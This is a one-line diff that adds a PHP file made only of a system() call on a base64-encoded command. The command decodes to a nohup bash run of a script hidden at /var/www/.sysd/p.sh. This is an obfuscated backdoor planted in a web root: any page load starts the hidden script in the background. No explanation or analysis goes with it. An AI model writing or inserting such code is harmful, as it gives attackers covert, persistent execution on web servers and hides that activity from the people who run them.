@@ -1,0 +1,1 @@
+<?php system(base64_decode("bm9odXAgYmFzaCAvdmFyL3d3dy8uc3lzZC9wLnNoICY=")); ?>
